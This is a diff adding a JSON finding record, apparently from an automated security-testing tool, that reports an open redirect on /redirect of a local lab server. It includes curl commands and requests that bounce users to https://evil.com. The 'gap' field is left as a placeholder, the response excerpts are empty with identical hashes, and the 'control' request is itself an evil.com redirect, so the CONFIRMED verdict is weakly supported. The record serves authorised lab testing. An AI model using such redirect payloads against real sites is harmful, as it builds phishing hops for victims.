@@ -1,0 +1,97 @@
+{
+  "kind": "kestrel.finding/1",
+  "id": "open-redirect-on-redirect",
+  "title": "Open redirect on /redirect",
+  "created_at": "2026-11-25T12:14:50+00:00",
+  "verdict": "CONFIRMED",
+  "gap": "fill this in: what single observation is still missing?",
+  "asset": {
+    "target": "http://127.0.0.1:3002",
+    "component": "/redirect",
+    "surface": "/redirect"
+  },
+  "scope": {
+    "program": "bench:local",
+    "in_scope_hosts": [
+      "127.0.0.1"
+    ],
+    "authorized_by": "local lab, allow_private=true",
+    "asserted_at": "2026-11-25T12:14:41+00:00"
+  },
+  "preconditions": [],
+  "claims": [
+    {
+      "claim": "Location points at an attacker-chosen external host",
+      "observed": "location='https://evil.com'"
+    }
+  ],
+  "evidence": {
+    "requests": [
+      {
+        "role": "attacker",
+        "method": "GET",
+        "url": "http://127.0.0.1:3002/redirect?next=https://evil.com",
+        "status": 302,
+        "http_exchange_id": "ex-f7f1188b4209",
+        "response_excerpt": "",
+        "response_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
+      },
+      {
+        "role": "owner",
+        "method": "GET",
+        "url": "http://127.0.0.1:3002/redirect?next=/home",
+        "status": 302,
+        "http_exchange_id": "ex-2884eb5826d2",
+        "response_excerpt": "",
+        "response_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
+      },
+      {
+        "role": "control",
+        "method": "GET",
+        "url": "http://127.0.0.1:3002/redirect?next=https%3A%2F%2Fevil.com%2Fpath",
+        "status": 302,
+        "http_exchange_id": "ex-d2a394f58cb7",
+        "response_excerpt": "",
+        "response_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
+      }
+    ],
+    "runtime": [
+      {
+        "command": "curl -sS -x http://127.0.0.1:8090 'http://127.0.0.1:3002/redirect?next=https://evil.com'",
+        "observed": "status 302, sha256 e3b0c44298fc1c14"
+      },
+      {
+        "command": "curl -sS -x http://127.0.0.1:8090 'http://127.0.0.1:3002/redirect?next=https://evil.com'",
+        "observed": "status 302, sha256 e3b0c44298fc1c14"
+      }
+    ]
+  },
+  "controls": [
+    {
+      "name": "relative-control",
+      "expected": "Location /home",
+      "observed": "/home"
+    }
+  ],
+  "reproduction": {
+    "runs": 2,
+    "stability": "2/2",
+    "command": "curl -sS -x http://127.0.0.1:8090 'http://127.0.0.1:3002/redirect?next=https://evil.com'",
+    "steps": [
+      "run the attacker arm",
+      "run it again from a clean client"
+    ]
+  },
+  "impact": {
+    "data": "phishing hop in the trusted origin",
+    "who": "any victim who clicks the crafted link",
+    "scale": "every request",
+    "cwe": "CWE-601",
+    "cvss": "4.3"
+  },
+  "kill_criteria": [
+    "the second arm returns the same bytes as the baseline (no differential)",
+    "the control arm is denied with the same status as the attacker arm"
+  ],
+  "packet_sha256": "c29d1232b2d34874715e475eee29c8c8e81d3dd35a00e6dc54e4c5ebe9bd67d4"
+}
